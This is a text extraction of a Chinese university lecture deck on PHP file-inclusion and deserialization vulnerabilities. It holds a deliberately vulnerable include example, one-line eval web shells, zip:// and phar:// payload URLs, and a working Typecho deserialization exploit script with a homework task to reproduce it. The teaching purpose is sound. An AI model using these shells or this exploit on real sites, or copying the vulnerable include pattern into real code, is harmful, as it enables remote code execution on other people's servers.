@@ -1,0 +1,998 @@
+# 16：第十二章   WEB渗透实战进阶.pdf
+共 46 页
+
+
+## 第 1 页
+软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期
+
+### 表格 1
+
+|  |
+|---|
+| 软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期 |
+
+## 第 2 页
+第十二章 WEB渗透实战进阶
+q知识点一：文件包含漏洞
+q知识点二：反序列化漏洞
+
+### 表格 1
+
+|  |
+|---|
+| 第十二章 WEB渗透实战进阶
+q知识点一：文件包含漏洞
+q知识点二：反序列化漏洞 |
+
+## 第 3 页
+知识点一
+文件包含漏洞
+
+### 表格 1
+
+|  |
+|---|
+| 知识点一
+文件包含漏洞 |
+
+## 第 4 页
+4
+
+## 第 5 页
+文件包含
+在开发web应用时，开发人员通常会将一些重复使用的代码写到单个文件中，再通过文件包含，将这些单个
+文件中的代码插入到其它需要用到它们的页面中。文件包含可以极大的提高应用开发的效率，减少开发人员
+的重复工作，有利于代码的维护与版本的更新。
+5
+
+### 表格 1
+
+|  |
+|---|
+| 文件包含
+在开发web应用时，开发人员通常会将一些重复使用的代码写到单个文件中，再通过文件包含，将这些单个
+文件中的代码插入到其它需要用到它们的页面中。文件包含可以极大的提高应用开发的效率，减少开发人员
+的重复工作，有利于代码的维护与版本的更新。
+5 |
+
+## 第 6 页
+下面便是一个在相同的框架中引入不同功能的示例代码，该代码可以从get请求中获取到用户需要访问的功
+能，并且将对应的功能文件包含进来。
+Index.php:
+<?php
+$file = $_GET[‘func’];
+include “$file”;
+?>
+6
+
+### 表格 1
+
+|  |
+|---|
+| 下面便是一个在相同的框架中引入不同功能的示例代码，该代码可以从get请求中获取到用户需要访问的功
+能，并且将对应的功能文件包含进来。
+Index.php:
+<?php
+$file = $_GET[‘func’];
+include “$file”;
+?>
+6 |
+
+## 第 7 页
+本地文件包含漏洞
+如果被包含文件的文件名是从用户处获得的，且没有经过恰当的检测，从而包含了预想之外的文
+件，导致了文件泄露甚至是恶意代码注入，这就是文件包含漏洞。如果被包含的文件储存在服务器
+上，那么对于应用来说，被包含的文件就在本地，就称之为本地文件包含漏洞。
+7
+
+### 表格 1
+
+|  |
+|---|
+| 本地文件包含漏洞
+如果被包含文件的文件名是从用户处获得的，且没有经过恰当的检测，从而包含了预想之外的文
+件，导致了文件泄露甚至是恶意代码注入，这就是文件包含漏洞。如果被包含的文件储存在服务器
+上，那么对于应用来说，被包含的文件就在本地，就称之为本地文件包含漏洞。
+7 |
+
+## 第 8 页
+场景二：包含日志文件
+Web服务器往往会将用户的请求记录在一个日志文件中，以供系统管理员审查。在Ubuntu系统下，apache默
+认的日志文件为/var/log/apache2/access.log。日志文件会记录用户的ip地址、访问的url、访问时间等信
+息。
+8
+
+### 表格 1
+
+|  |
+|---|
+| 场景二：包含日志文件
+Web服务器往往会将用户的请求记录在一个日志文件中，以供系统管理员审查。在Ubuntu系统下，apache默
+认的日志文件为/var/log/apache2/access.log。日志文件会记录用户的ip地址、访问的url、访问时间等信
+息。
+8 |
+
+## 第 9 页
+远程文件包含漏洞
+顾名思义，如果存在文件包含漏洞，且允许被包含的文件可以通过url获取，则称为远程文件包含漏洞。
+n 在PHP中，有两项关于PHP打开远程文件的设置，allow_url_fopen和allow_url_include：
+• allow_url_fopen设置是否允许PHP通过url打开文件，默认为On；
+• allow_url_include设置是否允许通过url打开的文件用于include等函数，默认为Off。
+n allow_url_fopen是allow_url_include开启的前提条件，只有allow_url_fopen与
+allow_url_include同时设置为On时，才可能存在远程文件包含漏洞。
+n 出于安全考虑，这两个变量的值只能在配置文件php.ini中更改。
+9
+
+### 表格 1
+
+|  |
+|---|
+| 远程文件包含漏洞
+顾名思义，如果存在文件包含漏洞，且允许被包含的文件可以通过url获取，则称为远程文件包含漏洞。
+n 在PHP中，有两项关于PHP打开远程文件的设置，allow_url_fopen和allow_url_include：
+• allow_url_fopen设置是否允许PHP通过url打开文件，默认为On；
+• allow_url_include设置是否允许通过url打开的文件用于include等函数，默认为Off。
+n allow_url_fopen是allow_url_include开启的前提条件，只有allow_url_fopen与
+allow_url_include同时设置为On时，才可能存在远程文件包含漏洞。
+n 出于安全考虑，这两个变量的值只能在配置文件php.ini中更改。
+9 |
+
+## 第 10 页
+10
+
+### 表格 1
+
+|  |
+|---|
+| 10 |
+
+## 第 11 页
+例如，在下面这个 数据包中， 所获取到的内容：
+http php://input
+<?php eval($_POST[‘pass’]);?>
+11
+
+### 表格 1
+
+|  |
+|---|
+| 例如，在下面这个 数据包中， 所获取到的内容：
+http php://input
+<?php eval($_POST[‘pass’]);?>
+11 |
+
+## 第 12 页
+课堂练习 （单选题 分）
+1 - 1
+Ø 不属于文件包含漏洞的是？
+包含日志文件
+A
+包含上传的合法文件
+B
+包含远端URL指定的资源
+C
+包含用作数据库连接的公用文件
+D
+12
+
+### 表格 1
+
+|  |
+|---|
+| 课堂练习 （单选题 分）
+1 - 1
+Ø 不属于文件包含漏洞的是？
+包含日志文件
+A
+包含上传的合法文件
+B
+包含远端URL指定的资源
+C
+包含用作数据库连接的公用文件
+D
+12 |
+
+## 第 13 页
+<form action="" enctype="multipart/form-data" method="post"
+实验一 name="uploadfile">上传文件：<input type="file" name="upfile" /><br>
+<input type="submit" value="上传" /></form>
+<?php
+if( is_uploaded_file($_FILES['upfile']['tmp_name'])){
+$upfile=$_FILES["upfile"];
+//获取数组里面的值
+$name=$upfile["name"];//上传文件的文件名
+修改php-apache2handler.ini，将
+$type=$upfile["type"];//上传文件的类型
+$size=$upfile["size"];//上传文件的大小
+allow_url_include开启。
+$tmp_name=$upfile["tmp_name"];//上传文件的临时存放路径
+if(($type=="image/jpeg")&&($size<100000)){
+//把上传的临时文件移动到up目录下面
+move_uploaded_file($tmp_name,'up/'.$name);
+$destination="up/".$name;
+echo $destination;
+}else{
+echo "error file type.";
+}
+} ?>
+13
+
+### 表格 1
+
+|  |  |
+|---|---|
+|  |  |
+| 实验一
+修改php-apache2handler.ini，将
+allow_url_include开启。 | <form action="" enctype="multipart/form-data" method="post"
+name="uploadfile">上传文件：<input type="file" name="upfile" /><br>
+<input type="submit" value="上传" /></form>
+<?php
+if( is_uploaded_file($_FILES['upfile']['tmp_name'])){
+$upfile=$_FILES["upfile"];
+//获取数组里面的值
+$name=$upfile["name"];//上传文件的文件名
+$type=$upfile["type"];//上传文件的类型
+$size=$upfile["size"];//上传文件的大小
+$tmp_name=$upfile["tmp_name"];//上传文件的临时存放路径
+if(($type=="image/jpeg")&&($size<100000)){
+//把上传的临时文件移动到up目录下面
+move_uploaded_file($tmp_name,'up/'.$name);
+$destination="up/".$name;
+echo $destination;
+}else{
+echo "error file type.";
+}
+} ?>
+13 |
+
+## 第 14 页
+实验一
+第一步：使用upload.php上传shell.jpg：
+<?php eval($_GET['pass']);?>
+第二步：访问http://127.0.0.1/a.php?page=up/shell.jpg&pass=phpinfo();
+14
+
+### 表格 1
+
+|  |
+|---|
+| 实验一
+第一步：使用upload.php上传shell.jpg：
+<?php eval($_GET['pass']);?>
+第二步：访问http://127.0.0.1/a.php?page=up/shell.jpg&pass=phpinfo();
+14 |
+
+## 第 15 页
+伪协议
+PHP
+PHP带有很多内置URL风格的封装协议，可用于类似fopen()、copy()、 file_exists() 和
+filesize() 的文件系统函数，可在include命令中使用。除了这些封装协议，还能注册自定
+义的封装协议。常见的协议有：
+file:// — 访问本地文件系统
+http:// — 访问 HTTP(s) 网址
+ftp:// — 访问 FTP(s) URLs
+php:// — 访问各个输入/输出流（I/O streams）
+zlib:// — 压缩流
+phar:// — PHP 归档
+…………
+15
+
+### 表格 1
+
+|  |
+|---|
+| 伪协议
+PHP
+PHP带有很多内置URL风格的封装协议，可用于类似fopen()、copy()、 file_exists() 和
+filesize() 的文件系统函数，可在include命令中使用。除了这些封装协议，还能注册自定
+义的封装协议。常见的协议有：
+file:// — 访问本地文件系统
+http:// — 访问 HTTP(s) 网址
+ftp:// — 访问 FTP(s) URLs
+php:// — 访问各个输入/输出流（I/O streams）
+zlib:// — 压缩流
+phar:// — PHP 归档
+…………
+15 |
+
+## 第 16 页
+伪协议
+PHP
+php.ini参数设置：在php.ini里有两个重要的参数allow_url_fopen、allow_url_include
+• allow_url_fopen:默认值是ON。允许url里的封装协议访问文件
+• allow_url_include:默认值是OFF。不允许包含url里的封装协议包含文件
+16
+https://www.cnblogs.com/smile2333/p/18128048#
+
+### 表格 1
+
+|  |
+|---|
+| 伪协议
+PHP
+php.ini参数设置：在php.ini里有两个重要的参数allow_url_fopen、allow_url_include
+• allow_url_fopen:默认值是ON。允许url里的封装协议访问文件
+• allow_url_include:默认值是OFF。不允许包含url里的封装协议包含文件
+16
+https://www.cnblogs.com/smile2333/p/18128048# |
+
+## 第 17 页
+1. php://filter
+php://filter 是一种元封装器，设计用于数据流打开时的筛选过滤应用。php://filter可
+以读取本地文件的内容，还可以对读取的内容进行编码处理。被include等函数包含的文件
+会被当作PHP文件一样进行处理，如果被包含的文件中有PHP代码，那么PHP代码将会执行，
+文件中PHP代码以外的内容，会直接返回给客户端。利用这个特性，攻击者可以获取到web页
+面的源代码。为后续的渗透工作提供帮助。下面的例子中，攻击者对index.php内容进行了
+base64编码，将获取到的字符串在本地进行base64解码后就能得到index.php的内容。
+17
+
+### 表格 1
+
+|  |
+|---|
+| 1. php://filter
+php://filter 是一种元封装器，设计用于数据流打开时的筛选过滤应用。php://filter可
+以读取本地文件的内容，还可以对读取的内容进行编码处理。被include等函数包含的文件
+会被当作PHP文件一样进行处理，如果被包含的文件中有PHP代码，那么PHP代码将会执行，
+文件中PHP代码以外的内容，会直接返回给客户端。利用这个特性，攻击者可以获取到web页
+面的源代码。为后续的渗透工作提供帮助。下面的例子中，攻击者对index.php内容进行了
+base64编码，将获取到的字符串在本地进行base64解码后就能得到index.php的内容。
+17 |
+
+## 第 18 页
+1. php://filter
+一个中间件，在读入或写入数据的时候对数据进行处理后输出的过程。可以获取指定文件源码。当
+它与包含函数结合时，php://filter流会被当作php文件执行。所以我们一般对其进行base64编
+码，让其不执行，展现在页面上。从而导致任意文件读取。
+使用的convert.base64-encode，是一种过滤器。
+18
+https://www.cnblogs.com/smile2333/p/18128048#
+
+### 表格 1
+
+|  |
+|---|
+| 1. php://filter
+一个中间件，在读入或写入数据的时候对数据进行处理后输出的过程。可以获取指定文件源码。当
+它与包含函数结合时，php://filter流会被当作php文件执行。所以我们一般对其进行base64编
+码，让其不执行，展现在页面上。从而导致任意文件读取。
+使用的convert.base64-encode，是一种过滤器。
+18
+https://www.cnblogs.com/smile2333/p/18128048# |
+
+## 第 19 页
+与
+2. phar:// zip://
+phar://与zip://可以获取压缩文件内的内容，如在hack.zip的压缩包中，有一个shell.php
+的文件，则可以通过phar://hack.zip/shell.php的方式访问压缩包内的文件，zip://也是
+类似。这两个协议不受文件后缀名的影响，将hack.zip改名为hack.jpg后，依然可以通过这
+种方式访问压缩包内的文件。
+/*常用payload*/
+http://www.xxx.com/index.php?func=zip://hack.jpg%23shell.php
+/*zip协议的用法为zip://hack.jpg#shell.php 由于#在http协议中有特
+，
+殊的含义，所以在发送请求时要对其进行url编码*/
+http://www.xxx.com/index.php?func=phar://hack.jpg/shell.php
+19
+
+### 表格 1
+
+|  |
+|---|
+| 与
+2. phar:// zip://
+phar://与zip://可以获取压缩文件内的内容，如在hack.zip的压缩包中，有一个shell.php
+的文件，则可以通过phar://hack.zip/shell.php的方式访问压缩包内的文件，zip://也是
+类似。这两个协议不受文件后缀名的影响，将hack.zip改名为hack.jpg后，依然可以通过这
+种方式访问压缩包内的文件。
+/*常用payload*/
+http://www.xxx.com/index.php?func=zip://hack.jpg%23shell.php
+/*zip协议的用法为zip://hack.jpg#shell.php 由于#在http协议中有特
+，
+殊的含义，所以在发送请求时要对其进行url编码*/
+http://www.xxx.com/index.php?func=phar://hack.jpg/shell.php
+19 |
+
+## 第 20 页
+课堂练习 （单选题 分）
+2 - 1
+Ø 不能访问文件内容的PHP伪协议是？
+php://input
+A
+file://
+B
+Zip://
+C
+Phar://
+D
+20
+
+### 表格 1
+
+|  |
+|---|
+| 课堂练习 （单选题 分）
+2 - 1
+Ø 不能访问文件内容的PHP伪协议是？
+php://input
+A
+file://
+B
+Zip://
+C
+Phar://
+D
+20 |
+
+## 第 21 页
+知识点二
+反序列化漏洞
+
+### 表格 1
+
+|  |
+|---|
+| 知识点二
+反序列化漏洞 |
+
+## 第 22 页
+22
+
+## 第 23 页
+序列化与反序列化
+序列化是指将对象、数组等数据结构转化为可以储存的格式的过程。程序在运行时，变量的值都是储存在内
+容中的，程序运行结束，操作系统就会将内存空间收回，要想要将内存中的变量写入磁盘中或是通过网络传
+输，就需要对其进行序列化操作，序列化能将一个对象转换成一个字符串。在PHP中，序列化后的字符串保
+存了对象所有的变量，但是不会保存对象的方法，只会保存类的名字。java、python和php等编程语言都有
+各自的序列化的机制。
+23
+
+### 表格 1
+
+|  |
+|---|
+| 序列化与反序列化
+序列化是指将对象、数组等数据结构转化为可以储存的格式的过程。程序在运行时，变量的值都是储存在内
+容中的，程序运行结束，操作系统就会将内存空间收回，要想要将内存中的变量写入磁盘中或是通过网络传
+输，就需要对其进行序列化操作，序列化能将一个对象转换成一个字符串。在PHP中，序列化后的字符串保
+存了对象所有的变量，但是不会保存对象的方法，只会保存类的名字。java、python和php等编程语言都有
+各自的序列化的机制。
+23 |
+
+## 第 24 页
+会创建一个example类的对象，并将其序列化后保存到serialize.txt中并打印到屏幕上。
+/*serialize.php*/
+<?php
+class example{
+private $message='hello world';
+public function set_message($message){
+$this->message=$message;
+}
+public function show_message(){
+echo $this->message;
+}
+}
+$object = new example();
+$serialized = serialize($object);
+file_put_contents('serialize.txt', $serialized);
+echo $serialized;
+?>
+24
+
+### 表格 1
+
+|  |
+|---|
+| 会创建一个example类的对象，并将其序列化后保存到serialize.txt中并打印到屏幕上。
+/*serialize.php*/
+<?php
+class example{
+private $message='hello world';
+public function set_message($message){
+$this->message=$message;
+}
+public function show_message(){
+echo $this->message;
+}
+}
+$object = new example();
+$serialized = serialize($object);
+file_put_contents('serialize.txt', $serialized);
+echo $serialized;
+?>
+24 |
+
+## 第 25 页
+上述代码运行的结果为：
+O:7:"example":1:{s:16:" example message";s:11:"hello world";}
+25
+
+### 表格 1
+
+|  |
+|---|
+| 上述代码运行的结果为：
+O:7:"example":1:{s:16:" example message";s:11:"hello world";}
+25 |
+
+## 第 26 页
+将序列化后的字符串恢复为数据结构的过程就叫做反序列化。为了能够反序列化一个对象，这个对象的类在
+执行反序列化的操作前必须已经定义过。
+/*unserialize.php*/
+<?php
+class example{
+private $message='hello world';
+public function set_message($message){
+$this->message=$message;
+}
+上述代码执行完后会在屏
+public function show_message(){
+幕上打印“unserialized
+echo $this->message;
+success”。
+}
+}
+$serialized = file_get_contents("serialize.txt");
+$object = unserialize($serialized);
+$object->set_message('unserialized success');
+$object->show_message();
+?>
+26
+
+### 表格 1
+
+|  |
+|---|
+| 将序列化后的字符串恢复为数据结构的过程就叫做反序列化。为了能够反序列化一个对象，这个对象的类在
+执行反序列化的操作前必须已经定义过。
+/*unserialize.php*/
+<?php
+class example{
+private $message='hello world';
+public function set_message($message){
+$this->message=$message;
+}
+上述代码执行完后会在屏
+public function show_message(){
+幕上打印“unserialized
+echo $this->message;
+success”。
+}
+}
+$serialized = file_get_contents("serialize.txt");
+$object = unserialize($serialized);
+$object->set_message('unserialized success');
+$object->show_message();
+?>
+26 |
+
+## 第 27 页
+魔术方法
+PHP
+PHP有一类特殊的方法，它们以__(两个下划线)开头，在特定的条件下会被调用，例如类的构造方法
+__construct()，它在实例化类的时候会被调用。下面是PHP中常见的一些魔术方法。
+__construct() 类的构造函数，创建新的对象时会被调用
+，
+__destruct() 类的析构函数，当对象被销毁时会被调用
+，
+__call() 在对象中调用一个不可访问方法时会被调用
+，
+__callStatic() 用静态方式中调用一个不可访问方法时调用
+，
+__get() 读取一个不可访问属性的值时会被调用
+，
+__set() 给不可访问的属性赋值时会被调用
+，
+__isset() 当对不可访问属性调用isset()或empty()时调用
+，
+__unset() 当对不可访问属性调用unset()时被调用。
+，
+__sleep() 执行serialize()时，先会调用这个函数
+，
+__wakeup() 执行unserialize()时，先会调用这个函数
+，
+__toString() 类被当成字符串时的回应方法
+，
+__invoke() 调用函数的方式调用一个对象时的回应方法
+，
+__set_state() 调用var_export()导出类时，此静态方法会被调用。
+，
+__clone() 当对象复制完成时调用
+，
+__autoload() 尝试加载未定义的类
+，
+__debugInfo() 打印所需调试信息
+，
+27
+
+### 表格 1
+
+|  |
+|---|
+| 魔术方法
+PHP
+PHP有一类特殊的方法，它们以__(两个下划线)开头，在特定的条件下会被调用，例如类的构造方法
+__construct()，它在实例化类的时候会被调用。下面是PHP中常见的一些魔术方法。
+__construct() 类的构造函数，创建新的对象时会被调用
+，
+__destruct() 类的析构函数，当对象被销毁时会被调用
+，
+__call() 在对象中调用一个不可访问方法时会被调用
+，
+__callStatic() 用静态方式中调用一个不可访问方法时调用
+，
+__get() 读取一个不可访问属性的值时会被调用
+，
+__set() 给不可访问的属性赋值时会被调用
+，
+__isset() 当对不可访问属性调用isset()或empty()时调用
+，
+__unset() 当对不可访问属性调用unset()时被调用。
+，
+__sleep() 执行serialize()时，先会调用这个函数
+，
+__wakeup() 执行unserialize()时，先会调用这个函数
+，
+__toString() 类被当成字符串时的回应方法
+，
+__invoke() 调用函数的方式调用一个对象时的回应方法
+，
+__set_state() 调用var_export()导出类时，此静态方法会被调用。
+，
+__clone() 当对象复制完成时调用
+，
+__autoload() 尝试加载未定义的类
+，
+__debugInfo() 打印所需调试信息
+，
+27 |
+
+## 第 28 页
+下面是一个使用PHP魔术方法的类的示例，在反序列化时，类中的__wakeup()方法会被调
+用，并输出“Hello World”
+<?php
+class magic{
+function __wakeup(){
+echo 'Hello World';
+}
+}
+$object = new magic();
+$serialized = serialize($object);
+unserialize($serialized);
+?>
+28
+
+### 表格 1
+
+|  |
+|---|
+| 下面是一个使用PHP魔术方法的类的示例，在反序列化时，类中的__wakeup()方法会被调
+用，并输出“Hello World”
+<?php
+class magic{
+function __wakeup(){
+echo 'Hello World';
+}
+}
+$object = new magic();
+$serialized = serialize($object);
+unserialize($serialized);
+?>
+28 |
+
+## 第 29 页
+反序列化漏洞
+PHP
+PHP反序列化漏洞又叫PHP对象注入漏洞。
+n 在一个应用中，如果传给unserialize()的参数是用户可控的，那么攻击者就可以
+通过传入一个精心构造的序列化字符串，利用PHP魔术方法来控制对象内部的变量
+甚至是函数。
+n 对这一类漏洞的利用，往往需要分析web应用的源代码。
+29
+
+### 表格 1
+
+|  |
+|---|
+| 反序列化漏洞
+PHP
+PHP反序列化漏洞又叫PHP对象注入漏洞。
+n 在一个应用中，如果传给unserialize()的参数是用户可控的，那么攻击者就可以
+通过传入一个精心构造的序列化字符串，利用PHP魔术方法来控制对象内部的变量
+甚至是函数。
+n 对这一类漏洞的利用，往往需要分析web应用的源代码。
+29 |
+
+## 第 30 页
+下面从一个现实场景中精简出的实例，将结合这个实例理解反序列化产生的原理以及如何对其进行利用。
+30
+
+### 表格 1
+
+|  |
+|---|
+| 下面从一个现实场景中精简出的实例，将结合这个实例理解反序列化产生的原理以及如何对其进行利用。
+30 |
+
+## 第 31 页
+31
+
+### 表格 1
+
+|  |
+|---|
+| 31 |
+
+## 第 32 页
+32
+
+### 表格 1
+
+|  |
+|---|
+| 32 |
+
+## 第 33 页
+n 该web应用通过$_GET[‘__typecho_config’]从用户处获
+取了反序列化的对象，满足反序列化漏洞的基本条件，
+unserialize()的参数可控，这里是漏洞的入口点。
+n 接下来，程序实例化了类Typecho_Db，类的参数是通过反
+序列化得到的$config。
+33
+
+### 表格 1
+
+|  |
+|---|
+| n 该web应用通过$_GET[‘__typecho_config’]从用户处获
+取了反序列化的对象，满足反序列化漏洞的基本条件，
+unserialize()的参数可控，这里是漏洞的入口点。
+n 接下来，程序实例化了类Typecho_Db，类的参数是通过反
+序列化得到的$config。
+33 |
+
+## 第 34 页
+如何利用？
+34
+
+### 表格 1
+
+|  |
+|---|
+| 如何利用？
+34 |
+
+## 第 35 页
+如何利用？
+35
+
+### 表格 1
+
+|  |
+|---|
+| 如何利用？
+35 |
+
+## 第 36 页
+36
+
+### 表格 1
+
+|  |
+|---|
+| 36 |
+
+## 第 37 页
+$exp = array(
+'adapter' => new Typecho_Feed()
+);
+echo base64_encode(serialize($exp));
+?>
+37
+
+### 表格 1
+
+|  |
+|---|
+| $exp = array(
+'adapter' => new Typecho_Feed()
+);
+echo base64_encode(serialize($exp));
+?>
+37 |
+
+## 第 38 页
+class Typecho_Feed {
+private $item;
+public function __construct(){
+$this->item = array(
+'author' => new Typecho_Request(),
+);
+}
+}
+38
+
+### 表格 1
+
+|  |
+|---|
+| class Typecho_Feed {
+private $item;
+public function __construct(){
+$this->item = array(
+'author' => new Typecho_Request(),
+);
+}
+}
+38 |
+
+## 第 39 页
+class Typecho_Request {
+private $_params = array();
+private $_filter = array();
+public function __construct(){
+$this->_params['screenName'] = 'phpinfo()';
+$this->_filter[0] = 'assert';
+}
+}
+39
+
+### 表格 1
+
+|  |
+|---|
+| class Typecho_Request {
+private $_params = array();
+private $_filter = array();
+public function __construct(){
+$this->_params['screenName'] = 'phpinfo()';
+$this->_filter[0] = 'assert';
+}
+}
+39 |
+
+## 第 40 页
+40
+
+### 表格 1
+
+|  |
+|---|
+| 40 |
+
+## 第 41 页
+/*exp.php*/
+<?php
+class Typecho_Feed
+{
+private $item;
+public function __construct(){
+$this->item = array(
+'author' => new Typecho_Request(),
+);
+}
+}
+41
+
+### 表格 1
+
+|  |
+|---|
+| /*exp.php*/
+<?php
+class Typecho_Feed
+{
+private $item;
+public function __construct(){
+$this->item = array(
+'author' => new Typecho_Request(),
+);
+}
+}
+41 |
+
+## 第 42 页
+class Typecho_Request
+{
+private $_params = array();
+private $_filter = array();
+public function __construct(){
+$this->_params['screenName'] = 'phpinfo()';
+$this->_filter[0] = 'assert';
+}
+}
+$exp = array(
+'adapter' => new Typecho_Feed()
+);
+echo base64_encode(serialize($exp));
+?>
+42
+
+### 表格 1
+
+|  |
+|---|
+| class Typecho_Request
+{
+private $_params = array();
+private $_filter = array();
+public function __construct(){
+$this->_params['screenName'] = 'phpinfo()';
+$this->_filter[0] = 'assert';
+}
+}
+$exp = array(
+'adapter' => new Typecho_Feed()
+);
+echo base64_encode(serialize($exp));
+?>
+42 |
+
+## 第 43 页
+43
+
+### 表格 1
+
+|  |
+|---|
+| 43 |
+
+## 第 44 页
+44
+
+### 表格 1
+
+|  |
+|---|
+| 44 |
+
+## 第 45 页
+作业十三：复现反序列化漏洞（附件题 分）
+- 100
+Ø 题目：复现12.2.3中的反序列化漏洞，并执行其他的系统命令。
+Ø 提示：请使用“实验报告模板.docx”。
+Ø DDL：一周（下周二中午12:00:00）
+Ø 津南实验楼A区204
+45
+
+### 表格 1
+
+|  |
+|---|
+| 作业十三：复现反序列化漏洞（附件题 分）
+- 100
+Ø 题目：复现12.2.3中的反序列化漏洞，并执行其他的系统命令。
+Ø 提示：请使用“实验报告模板.docx”。
+Ø DDL：一周（下周二中午12:00:00）
+Ø 津南实验楼A区204
+45 |
+
+## 第 46 页
+软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期
+
+### 表格 1
+
+|  |
+|---|
+| 软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期 |
